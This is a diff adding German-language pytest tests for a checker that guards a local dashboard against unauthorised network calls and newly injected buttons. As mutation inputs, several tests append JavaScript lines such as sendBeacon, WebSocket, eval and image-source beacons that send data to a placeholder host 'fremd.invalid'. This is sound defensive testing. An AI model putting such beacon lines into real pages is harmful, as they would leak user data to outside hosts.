@@ -29,6 +29,17 @@ def pruefer():
     return mod
 
 
+def test_w16_rolle_planer_im_soll(pruefer):
+    # W13/51: Nachbar test_e16_ci_links_zeigen_auf_baupruefung prueft nur Links.
+    # Der echte Detail-Pruefpfad muss dieselbe sichtbare Marke erwarten wie die Seite.
+    daten = {'zuletzt': [{'nr': 7, 'titel': 'Probe', 'marken': ['rolle:planer']}]}
+    widget = {'options': {'teil': 'ti_zuletzt'}, 'url': 'tickets.json'}
+    soll, _ = pruefer.w8_zeilen_soll(widget, {'tickets': {'daten': daten}}, alle=True)
+    assert 'Rolle: Planer' in str(soll)
+    assert 'rolle:planer' not in str(soll)
+    assert pruefer.e13_markenwort_soll('unbekannt') == 'unbekannt'
+
+
 def test_e16_direkt_bindet_projekt_ablauf_und_papier(pruefer, tmp_path, monkeypatch):
     import cockpit_quellen as cq
     for rel in ('scripts', 'papier/docs/worker', 'papier/docs/vorhaben'):
@@ -1451,12 +1462,134 @@ def test_ampel_kollision_json_nur_zur_erkennung_einmal(pruefer, monkeypatch, fol
                                       {'go-nachpruefung'})
 
 
+def test_w16_z5_regel_ohne_fingerabdruck(pruefer, tmp_path):
+    # Nachbar: test_w16_z5_ausnahme_nur_dieses_feld. Kommentar darf bestehen,
+    # dynamische Knopferzeugung und alternative Netzwege weiterhin nicht.
+    pfade = ('tools/cockpit/assets/abo_eingabe.js', 'tools/cockpit/glance.yml',
+             'scripts/cockpit_abo_dienst.py')
+    for rel in pfade:
+        p = tmp_path / rel
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_text((pruefer.ROOT / rel).read_text(encoding='utf-8'), encoding='utf-8')
+    js = tmp_path / pfade[0]
+    dienst = tmp_path / pfade[2]
+    dienst.write_text(dienst.read_text(encoding='utf-8') + '\n# Kommentar ohne Wirkung\n', encoding='utf-8')
+    original = js.read_text(encoding='utf-8')
+    assert pruefer.z5_abo_ausnahme(tmp_path)
+    for zusatz in ('document.createElement("button");',
+                   'const tag = "button"; document.createElement(tag);',
+                   'x.setAttribute("data-act", "sichern");',
+                   'const attr = "data-act"; x.setAttribute(attr, "sichern");',
+                   'new WebSocket("ws://fremd.invalid");',
+                   'new EventSource("http://fremd.invalid");',
+                   'eval("x");', 'new Function("x");', 'import("x");',
+                   'location.href = "http://fremd.invalid";',
+                   # Jede Schreibweise eines neuen Knopfs.
+                   "const a = `<button data-act='fremd'>`;", 'const a = `<button data-act=fremd>`;',
+                   'const a = `<button DATA-ACT = "Fremd-2">`;',
+                   # „//“ im Vorlagen-Text ist kein Kommentar und verdeckt nichts.
+                   'const u = `http://x`; fetch(u);',
+                   'const u = `a ${"b" + `c`} //`; fetch(u);'):
+        js.write_text(original + '\n' + zusatz, encoding='utf-8')
+        assert not pruefer.z5_abo_ausnahme(tmp_path), zusatz
+    # Kommentare nach Vorlagen-Text und Regex bleiben Kommentare.
+    for zusatz in ('const u = `x ${1 + 1}`; // fetch(u) data-act="fremd"',
+                   'const r = /["\'`]/g; /* fetch(u) */'):
+        js.write_text(original + '\n' + zusatz, encoding='utf-8')
+        assert pruefer.z5_abo_ausnahme(tmp_path), zusatz
+
+
+def test_w16_z5_ausnahme_nur_dieses_feld(pruefer, tmp_path):
+    """W13 E8c-3 / Beispiel 50. Nachbar test_z5_dateiarten_und_fundstellen
+    prueft nur allgemeine Muster, nicht die Grenze einer lokalen Ausnahme.
+    Faengt auch neue Knopferzeugung ohne bereits bekanntes Schreibmuster.
+    """
+    pfade = ('tools/cockpit/assets/abo_eingabe.js', 'tools/cockpit/assets/cockpit.js',
+             'tools/cockpit/glance.yml', 'scripts/cockpit_abo_dienst.py',
+             'scripts/cockpit_erzeuger.py', 'scripts/cockpit_quellen.py')
+    faelle = {
+        'original': None,
+        'zweites_fetch': ('tools/cockpit/assets/abo_eingabe.js', '\nfetch(DIENST + pfad);'),
+        'beacon': ('tools/cockpit/assets/abo_eingabe.js', '\nnavigator.sendBeacon(DIENST, "x");'),
+        'formular': ('tools/cockpit/assets/abo_eingabe.js', '\nconst form = `<form></form>`;'),
+        'adresse': ('tools/cockpit/glance.yml', 'adresse'),
+        'aktion': ('scripts/cockpit_abo_dienst.py', '\nAKTIONEN["fremd"] = None\n'),
+        'knopf': ('tools/cockpit/assets/abo_eingabe.js', '\nconst neu = `<button data-act="fremd">Neu</button>`;'),
+        'dynamischer_knopf': ('tools/cockpit/assets/abo_eingabe.js', '\ndocument.createElement("button");'),
+        'andere_datei': ('tools/cockpit/assets/cockpit.js', '\nfetch(DIENST + pfad);'),
+    }
+    for fall, mutation in faelle.items():
+        root = tmp_path / fall
+        for rel in pfade:
+            p = root / rel
+            p.parent.mkdir(parents=True, exist_ok=True)
+            p.write_text((pruefer.ROOT / rel).read_text(encoding='utf-8'), encoding='utf-8')
+        if mutation:
+            rel, zusatz = mutation
+            p = root / rel
+            t = p.read_text(encoding='utf-8')
+            t = t.replace('http://127.0.0.1:@@ABO_PORT@@', 'http://fremd.invalid') if fall == 'adresse' else t + zusatz
+            p.write_text(t, encoding='utf-8')
+        funde = pruefer.z5_funde(root)
+        if fall == 'original':
+            assert pruefer.z5_abo_ausnahme(root), fall
+            assert not funde['browser_konfiguration'] and not funde['schaltflaechen_mit_wirkung'], funde
+        else:
+            assert funde['browser_konfiguration'] or funde['schaltflaechen_mit_wirkung'], fall
+            if fall != 'andere_datei':
+                assert not pruefer.z5_abo_ausnahme(root), fall
+
+
+def test_w16_z5_pfade_fest(pruefer, tmp_path):
+    # Nachbar: test_w16_z5_regel_ohne_fingerabdruck prueft Netzwege, nicht Pfade.
+    pfade = ('tools/cockpit/assets/abo_eingabe.js', 'tools/cockpit/glance.yml',
+             'scripts/cockpit_abo_dienst.py')
+    for rel in pfade:
+        p = tmp_path / rel
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_text((pruefer.ROOT / rel).read_text(encoding='utf-8'), encoding='utf-8')
+    js = tmp_path / pfade[0]
+    original = js.read_text(encoding='utf-8')
+    assert pruefer.z5_abo_ausnahme(tmp_path)
+    for zusatz in ("ruf('@fremd.example/x', koerper);", "ruf('@fremd.example/x');",
+                   "ruf('/stand' + x);", "ruf(ziel);", "const r = ruf; r('@x');",
+                   "pfad = '@fremd.example';", "pfad += '@fremd.example';"):
+        js.write_text(original + '\n' + zusatz, encoding='utf-8')
+        assert not pruefer.z5_abo_ausnahme(tmp_path), zusatz
+
+
+def test_w16_z5_weitere_netzwege_fallen_auf(pruefer, tmp_path):
+    # Nachbar: test_w16_z5_regel_ohne_fingerabdruck prueft Skript-Netzwege, nicht
+    # Adressen, die der Browser beim Laden oder Oeffnen selbst abruft.
+    pfade = ('tools/cockpit/assets/abo_eingabe.js', 'tools/cockpit/glance.yml',
+             'scripts/cockpit_abo_dienst.py')
+    for rel in pfade:
+        p = tmp_path / rel
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_text((pruefer.ROOT / rel).read_text(encoding='utf-8'), encoding='utf-8')
+    js = tmp_path / pfade[0]
+    original = js.read_text(encoding='utf-8')
+    assert pruefer.z5_abo_ausnahme(tmp_path)
+    ziel = "'http://fremd.invalid/?' + st.summe"
+    for zusatz in ('new Image();', f'bild.src = {ziel};', f'bild.src += {ziel};',
+                   f'verweis.href = {ziel};', f"bild['src'] = {ziel};",
+                   f"bild.setAttribute('src', {ziel});", f"v.setAttribute('href', {ziel});",
+                   f'window.open({ziel});', f'open({ziel});',
+                   'const v = `<img src="http://fremd.invalid/">`;',
+                   'const v = `<a HREF = http://fremd.invalid/>x</a>`;',
+                   'const v = `<i style="background:url(http://fremd.invalid/)"></i>`;'):
+        js.write_text(original + '\n' + zusatz, encoding='utf-8')
+        assert not pruefer.z5_abo_ausnahme(tmp_path), zusatz
+
+
 def test_z5_liste_aller_gelesenen_knopfe_und_unbekannter_laut(pruefer, tmp_path):
     f = pruefer.z5_funde(pruefer.ROOT)
     # W14 E6: zwölf bisherige Fundzeilen + eigene Zähler-Bedienzeile (Alle auf/zu).
     # Beide Knöpfe teilen die Quellzeile und den vorhandenen rein lokalen Handler.
     # W13 E6b: eigene zwei Fundzeilen der Bereich-7-Liste, gleicher lokaler Handler.
-    assert len(f['schaltflaechen']) == 15
+    # E8c: genau ein zusaetzlicher, artefaktgebundener Ausnahme-Nachweis.
+    assert len(f['schaltflaechen']) == 16
+    assert sum(r['einordnung'].startswith('Einzige freigegebene') for r in f['schaltflaechen']) == 1
     neue = [r for r in f['schaltflaechen'] if 'class="dl-alle"' in r['zeile']]
     assert any('Alle aufklappen' in r['zeile'] for r in neue)
     assert any('Alle zuklappen' in r['zeile'] for r in neue)
